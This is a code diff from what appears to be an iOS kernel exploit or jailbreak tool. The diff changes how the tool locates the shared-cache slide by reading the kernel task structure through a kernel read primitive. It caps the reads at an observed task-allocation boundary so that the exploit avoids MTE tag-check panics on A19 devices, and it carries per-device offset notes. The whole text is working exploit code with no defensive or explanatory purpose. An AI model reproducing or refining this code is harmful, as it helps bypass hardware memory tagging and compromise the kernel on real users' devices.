@@ -524,21 +524,30 @@ static BOOL RCResolveSharedCacheSlide(RCDemoLayout *layout, NSString **error)
         return RCFail(error, @"could not read the live shared-cache slide");
     }
     // The task pointer carries the MTE tag of its allocation. A read that
-    // crosses into the next page uses the old tag and the kernel panics with
-    // a tag-check fault before RCRead can return an error. Never request bytes
-    // beyond the page containing self_task.
+    // crosses either the task allocation or its page can use the old tag and
+    // the kernel panics with a tag-check fault before RCRead can return an
+    // error. Never request bytes beyond the allocation.
     const size_t pageSize = (size_t)getpagesize();
     const size_t pageRemaining = pageSize -
         ((size_t)layout->self_task & (pageSize - 1));
-    enum { RCSlideScanStart = 0x480, RCSlideScanEnd = 0x880 };
+    enum { RCSlideScanStart = 0x480, RCSlideScanEnd = 0x880,
+           RCMTETaskAllocationEnd = 0x6d8 };
+    uint64_t mteReadLimit = pageRemaining;
+    if (RCKernelUsesMTE() && mteReadLimit > RCMTETaskAllocationEnd) {
+        // A19/24A446 and A19/24A5390f faults both showed the next allocation's
+        // tag at task+0x6d8. Stay inside that observed task allocation. A
+        // future larger task will fail closed here instead of panicking.
+        mteReadLimit = RCMTETaskAllocationEnd;
+    }
     uint32_t scanEnd = RCSlideScanEnd;
-    if (RCKernelUsesMTE() && (uint64_t)scanEnd + sizeof(uint32_t) > pageRemaining) {
-        if (pageRemaining < sizeof(uint32_t)) {
-            return RCFail(error, @"live task slide field is not in the task page");
+    if (RCKernelUsesMTE() &&
+        (uint64_t)scanEnd + sizeof(uint32_t) > mteReadLimit) {
+        if (mteReadLimit < sizeof(uint32_t)) {
+            return RCFail(error, @"live task slide field is not in the task allocation");
         }
-        scanEnd = (uint32_t)pageRemaining - (uint32_t)sizeof(uint32_t);
+        scanEnd = (uint32_t)mteReadLimit - (uint32_t)sizeof(uint32_t);
         if (scanEnd < RCSlideScanStart) {
-            return RCFail(error, @"live task slide page has no scannable window");
+            return RCFail(error, @"live task slide allocation has no scannable window");
         }
     }
     const KRWDuoRemoteCallOffsets *staticRow =
@@ -550,11 +559,11 @@ static BOOL RCResolveSharedCacheSlide(RCDemoLayout *layout, NSString **error)
     // location against the live slide whenever it is readable; a stale table
     // row must not win (iPad13,4/24A446 records 0x4c4 but the live field is
     // elsewhere). Only an MTE target whose table location lies beyond the
-    // task pointer's tagged page, with Force Dynamic Offsets off, uses the
-    // table value without a read because probing that page would panic.
+    // task allocation, with Force Dynamic Offsets off, uses the table value
+    // without a read because probing the next tag would panic.
     if (staticSlide && layout->target == RCDemoTargetDuo) {
         const BOOL tableLocationReadable = !RCKernelUsesMTE() ||
-            (uint64_t)staticSlide + sizeof(uint32_t) <= pageRemaining;
+            (uint64_t)staticSlide + sizeof(uint32_t) <= mteReadLimit;
         if (tableLocationReadable) {
             uint32_t value = 0;
             if (RCRead(layout->self_task + staticSlide, &value, sizeof(value)) &&
@@ -570,11 +579,10 @@ static BOOL RCResolveSharedCacheSlide(RCDemoLayout *layout, NSString **error)
     size_t matches = 0;
     uint32_t selected = 0;
     // On static-less targets (or a stale listed hint) scan only the part of
-    // 0x480..0x880 that lies in self_task's page. The field can sit outside
-    // the old 0x620..0x660 window (real rows span 0x494..0x840), and some of
-    // those offsets are beyond the first page on MTE kernels. Those targets
-    // must fail closed rather than issue a tag-checking read into another page.
-    // The whole block is now page-bounded, so one read is safe.
+    // 0x480..0x880 that lies inside self_task's MTE allocation and page. The
+    // field can sit outside the old 0x620..0x660 window (real rows span
+    // 0x494..0x840), but on MTE kernels it must never cross into the next
+    // allocation's tag. The whole block is now allocation-bounded.
     uint8_t slideWindow[RCSlideScanEnd - RCSlideScanStart + sizeof(uint32_t)] = {0};
     const size_t windowSize = (size_t)scanEnd - RCSlideScanStart +
         sizeof(uint32_t);
